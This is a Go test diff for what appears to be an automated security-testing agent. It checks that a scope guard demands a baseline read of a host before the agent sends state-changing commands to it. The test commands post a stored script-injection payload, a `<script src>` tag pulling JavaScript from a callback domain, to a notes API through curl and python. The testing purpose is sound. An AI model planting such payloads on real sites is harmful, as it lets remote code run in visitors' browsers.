@@ -187,3 +187,27 @@ func TestHuntTurnsArePerAccount(t *testing.T) {
 		t.Error("the run that waited does not hold the account")
 	}
 }
+
+// A callback address in a body is no host the command changes: the check names the
+// target, not AutoAR, which the scope guard keeps closed.
+func TestCallbackAddressNeedsNoBaseline(t *testing.T) {
+	SetHuntLeases(true)
+	SetCallbackHost(func() string { return "autoar.example.com" })
+	t.Cleanup(func() { SetHuntLeases(false); SetCallbackHost(nil) })
+	ctx := WithStatefulActor(WithStatefulGuard(context.Background(), NewStatefulTargetGuard()), "1", 10)
+	const script = `<script src="https://autoar.example.com/c/abcdefghijklmnopqrstuvwx.js"></script>`
+	for name, cmd := range map[string]string{
+		"a file":   "cat > b.json <<'EOF'\n{\"text\":\"" + strings.ReplaceAll(script, `"`, `\"`) + "\"}\nEOF\ncurl -X POST http://%s/api/notes --data-binary @b.json",
+		"a script": `python3 -c "import requests; requests.post('http://%s/api/notes', json={'text': '` + strings.ReplaceAll(script, `"`, "") + `'})"`,
+	} {
+		host := strings.ReplaceAll(name, " ", "-") + ".shop.example"
+		post := toolInput(t, map[string]string{"command": strings.ReplaceAll(cmd, "%s", host)})
+		if err := CheckStatefulTool(ctx, "Bash", post, "", ""); err == nil || !strings.Contains(err.Error(), "required for host "+host+":") {
+			t.Errorf("%s before the first read: %v", name, err)
+		}
+		RecordStatefulReadOnly(ctx, "Bash", toolInput(t, map[string]string{"command": "curl http://" + host + "/"}), "", "")
+		if err := CheckStatefulTool(ctx, "Bash", post, "", ""); err != nil {
+			t.Errorf("%s: %v", name, err)
+		}
+	}
+}
